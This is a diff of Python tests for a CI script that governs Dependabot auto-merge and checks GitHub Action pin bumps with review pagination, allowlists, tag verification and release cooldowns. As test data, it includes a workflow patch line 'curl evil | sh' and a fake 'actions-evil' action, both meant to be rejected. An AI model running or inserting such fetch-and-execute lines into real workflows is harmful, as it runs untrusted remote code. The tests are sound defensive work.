@@ -331,6 +331,105 @@ def test_an_ineligible_pr_with_nothing_to_revoke_makes_no_write(monkeypatch):
     assert calls == []
 
 
+@pytest.mark.parametrize("reviews", [
+    [],
+    [
+        _approval(1, body="LGTM", user_type="User"),
+        _approval(2, body="Auto-approved by dependabot-auto-merge", user_type="Bot"),
+        _approval(3, user_type="User"),
+    ],
+])
+def test_ineligible_pr_armed_by_other_workflow_keeps_auto_merge(monkeypatch, capsys, reviews):
+    _set_main_env(monkeypatch)
+    monkeypatch.setattr(churn, "gh_json",
+                        _view(["src/app.py"], armed={"enabledAt": "x"}, reviews=reviews))
+    calls = _record(monkeypatch)
+    churn.main()
+    assert calls == []
+    assert "leaving it untouched" in capsys.readouterr().out
+
+
+def test_ineligible_pr_with_dismissed_our_approval_still_disables_auto_merge(monkeypatch):
+    _set_main_env(monkeypatch)
+    monkeypatch.setattr(churn, "gh_json",
+                        _view(["src/app.py"], armed={"enabledAt": "x"},
+                              reviews=[_approval(1, state="DISMISSED")]))
+    calls = _record(monkeypatch)
+    churn.main()
+    assert len(calls) == 1
+    assert any("--disable-auto" in c for c in calls)
+    assert not any("/dismissals" in a for c in calls for a in c)
+
+
+def _paged_view(files, *, head=HEAD, armed=None, pages=None, fail_page=None):
+    def gh_json(*args):
+        if args[:2] == ("pr", "view"):
+            return {"files": [{"path": f} for f in files], "labels": [],
+                    "headRefOid": head, "autoMergeRequest": armed}
+        if args[0] == "api":
+            path = args[1]
+            page = 1
+            if "&page=" in path:
+                page = int(path.split("&page=")[1])
+            if fail_page == page:
+                raise churn.subprocess.CalledProcessError(1, ["gh", *args], output="", stderr="HTTP 502")
+            return list(pages.get(page, []))
+        raise AssertionError(f"unexpected gh_json: {args}")
+    return gh_json
+
+
+@pytest.mark.parametrize("our_state,expect_dismiss", [("APPROVED", True), ("DISMISSED", False)])
+def test_revoke_paginates_to_find_our_review_on_page_2(monkeypatch, our_state, expect_dismiss):
+    _set_main_env(monkeypatch)
+    page1 = [_approval(i, body="LGTM", user_type="User") for i in range(1, 101)]
+    page2 = [_approval(101, state=our_state)]
+    monkeypatch.setattr(churn, "gh_json",
+                        _paged_view(["src/app.py"], armed={"enabledAt": "x"},
+                                    pages={1: page1, 2: page2}))
+    calls = _record(monkeypatch)
+    churn.main()
+    assert any("--disable-auto" in c for c in calls)
+    assert any("/dismissals" in a for c in calls for a in c) is expect_dismiss
+
+
+def test_revoke_paginates_and_leaves_foreign_auto_merge_untouched(monkeypatch, capsys):
+    _set_main_env(monkeypatch)
+    page1 = [_approval(i, body="LGTM", user_type="User") for i in range(1, 101)]
+    page2 = [_approval(i, body="LGTM", user_type="User") for i in range(101, 106)]
+    monkeypatch.setattr(churn, "gh_json",
+                        _paged_view(["src/app.py"], armed={"enabledAt": "x"},
+                                    pages={1: page1, 2: page2}))
+    calls = _record(monkeypatch)
+    churn.main()
+    assert calls == []
+    assert "leaving it untouched" in capsys.readouterr().out
+
+
+def test_revoke_disables_auto_merge_fail_closed_when_reviews_truncated(monkeypatch, capsys):
+    _set_main_env(monkeypatch)
+    full_page = [_approval(i, body="LGTM", user_type="User") for i in range(1, 101)]
+    pages = {p: full_page for p in range(1, churn.MAX_REVIEW_PAGES + 1)}
+    monkeypatch.setattr(churn, "gh_json",
+                        _paged_view(["src/app.py"], armed={"enabledAt": "x"}, pages=pages))
+    calls = _record(monkeypatch)
+    churn.main()
+    assert any("--disable-auto" in c for c in calls)
+    assert "fail-closed" in capsys.readouterr().out
+
+
+def test_revoke_disables_auto_merge_and_exits_nonzero_on_page_2_error(monkeypatch):
+    _set_main_env(monkeypatch)
+    page1 = [_approval(i, body="LGTM", user_type="User") for i in range(1, 101)]
+    monkeypatch.setattr(churn, "gh_json",
+                        _paged_view(["src/app.py"], armed={"enabledAt": "x"},
+                                    pages={1: page1}, fail_page=2))
+    calls = _record(monkeypatch)
+    with pytest.raises(SystemExit) as exc:
+        churn.main()
+    assert exc.value.code == 1
+    assert any("--disable-auto" in c for c in calls)
+
+
 @pytest.mark.parametrize("failing", ["/dismissals", "--disable-auto"])
 def test_a_revoke_that_fails_exits_non_zero(monkeypatch, failing):
     _set_main_env(monkeypatch)
@@ -383,7 +482,16 @@ def test_a_dependabot_pr_mixing_workflows_and_other_files_is_not_a_pin_bump():
     ([{"filename": WF, "status": "modified", "patch": "x"}] * 100, "too many"),
     ([{"filename": WF, "status": "modified", "patch":
        "@@ -1 +1 @@\n-  uses: actions/checkout@" + "a" * 40 + "\n"
-       "+  uses: actions/checkout@" + "b" * 40 + "\n"}], "not an infra-commons"),
+       "+  uses: actions/checkout@" + "b" * 40 + "\n"}], "matching major version comments"),
+    ([{"filename": WF, "status": "modified", "patch":
+       "@@ -1 +1 @@\n-  uses: actions/setup-python@" + "a" * 40 + " # v6.2.0\n"
+       "+  uses: actions/setup-python@" + "b" * 40 + " # v7.1.0\n"}], "major version change"),
+    ([{"filename": WF, "status": "modified", "patch":
+       "@@ -1 +1 @@\n-  uses: aquasecurity/trivy-action@" + "a" * 40 + " # v0.28.0\n"
+       "+  uses: aquasecurity/trivy-action@" + "b" * 40 + " # v0.29.0\n"}], "not an infra-commons"),
+    ([{"filename": WF, "status": "modified", "patch":
+       "@@ -1 +1 @@\n-  uses: actions-evil/x@" + "a" * 40 + " # v1.0.0\n"
+       "+  uses: actions-evil/x@" + "b" * 40 + " # v1.1.0\n"}], "not an infra-commons"),
     ([{"filename": WF, "status": "modified", "patch":
        PIN_PATCH + "+      run: curl evil | sh\n"}], "adds or removes"),
     ([{"filename": WF, "status": "modified", "patch":
@@ -433,3 +541,79 @@ def test_main_revokes_unless_the_verdict_passed_on_this_head(monkeypatch, verdic
     calls = _pin_main(monkeypatch, verdict)
     assert not any(_is_approve(c) for c in calls)
     assert any("/dismissals" in a for c in calls for a in c)
+
+
+def test_official_actions_and_azure_are_pin_bump_candidates_and_tag_verified():
+    assert churn.is_pin_bump_candidate(DEP, DEP, [WF]) is True
+    old_sha, new_sha, base_sha = "a" * 40, "b" * 40, "d" * 40
+    ext_files = [
+        {"filename": WF, "status": "modified", "patch":
+         f"@@ -1 +1 @@\n-  uses: actions/create-github-app-token@{old_sha} # v3.4.0\n"
+         f"+  uses: actions/create-github-app-token@{new_sha} # v3.5.0\n"},
+        {"filename": ".github/workflows/az.yml", "status": "modified", "patch":
+         f"@@ -1 +1 @@\n-  uses: azure/login@{old_sha} # v3\n"
+         f"+  uses: azure/login@{new_sha} # v3\n"},
+    ]
+    assert churn.pin_bump_reason(ext_files) is None
+
+    def make_fetch(tok_tags, tok_rel=None, tok_commit=None):
+        api = {
+            f"repos/{REPO}/pulls/1": {
+                "user": {"login": DEP}, "base": {"sha": base_sha},
+                "head": {"sha": HEAD, "repo": {"full_name": REPO}}},
+            f"repos/{REPO}/compare/{base_sha}...{HEAD}": {
+                "files": ext_files, "total_commits": 1,
+                "commits": [{"sha": HEAD, "author": {"login": DEP},
+                             "committer": {"login": "web-flow"},
+                             "commit": {"verification": {"verified": True}}}]},
+            "repos/actions/create-github-app-token/tags?per_page=100": tok_tags,
+            "repos/actions/create-github-app-token/releases/tags/v3.5.0": (
+                tok_rel if tok_rel is not None else {
+                    "tag_name": "v3.5.0", "published_at": "2026-01-01T00:00:00Z",
+                    "draft": False, "prerelease": False}),
+            f"repos/actions/create-github-app-token/commits/{new_sha}": (
+                tok_commit if tok_commit is not None else {
+                    "commit": {"committer": {"date": "2025-12-31T00:00:00Z"}}}),
+            "repos/azure/login/tags?per_page=100": [
+                {"name": "v3", "commit": {"sha": new_sha}},
+                {"name": "v3.1.1", "commit": {"sha": new_sha}},
+                {"name": "v3.1.0", "commit": {"sha": old_sha}}],
+            "repos/azure/login/releases/tags/v3.1.1": {
+                "tag_name": "v3.1.1", "published_at": "2026-01-01T00:00:00Z",
+                "draft": False, "prerelease": False},
+            f"repos/azure/login/commits/{new_sha}": {
+                "commit": {"committer": {"date": "2025-12-31T00:00:00Z"}}},
+        }
+        return lambda path: api[path]
+
+    ok = make_fetch([{"name": "v3.5.0", "commit": {"sha": new_sha}},
+                     {"name": "v3.4.0", "commit": {"sha": old_sha}}])
+    assert churn.pin_bump_verdict(ok, REPO, "1") == (None, HEAD)
+    assert "not a tagged v3.x release" in churn.pin_bump_verdict(make_fetch([]), REPO, "1")[0]
+    downgrade = make_fetch([{"name": "v3.4.0", "commit": {"sha": new_sha}},
+                            {"name": "v3.5.0", "commit": {"sha": old_sha}}])
+    assert "must not downgrade" in churn.pin_bump_verdict(downgrade, REPO, "1")[0]
+    untagged_old = make_fetch([{"name": "v3.5.0", "commit": {"sha": new_sha}}])
+    assert "old pin has no v3.x release tag" in churn.pin_bump_verdict(untagged_old, REPO, "1")[0]
+    fresh_pub = (churn.datetime.now(churn.timezone.utc) - churn.timedelta(hours=12)
+                 ).isoformat().replace("+00:00", "Z")
+    fresh_cdate = (churn.datetime.now(churn.timezone.utc) - churn.timedelta(hours=13)
+                   ).isoformat().replace("+00:00", "Z")
+    fresh = make_fetch(
+        [{"name": "v3.5.0", "commit": {"sha": new_sha}},
+         {"name": "v3.4.0", "commit": {"sha": old_sha}}],
+        tok_rel={"tag_name": "v3.5.0", "published_at": fresh_pub,
+                 "draft": False, "prerelease": False},
+        tok_commit={"commit": {"committer": {"date": fresh_cdate}}},
+    )
+    assert "release cooldown" in churn.pin_bump_verdict(fresh, REPO, "1")[0]
+    postdated = make_fetch(
+        [{"name": "v3.5.0", "commit": {"sha": new_sha}},
+         {"name": "v3.4.0", "commit": {"sha": old_sha}}],
+        tok_commit={"commit": {"committer": {"date": "2026-06-01T00:00:00Z"}}},
+    )
+    assert "commit postdates" in churn.pin_bump_verdict(postdated, REPO, "1")[0]
+    unlisted = [{"filename": WF, "status": "modified", "patch":
+                 f"@@ -1 +1 @@\n-  uses: actions/unlisted-action@{old_sha} # v1.0.0\n"
+                 f"+  uses: actions/unlisted-action@{new_sha} # v1.1.0\n"}]
+    assert "allowlisted official action" in churn.pin_bump_reason(unlisted)
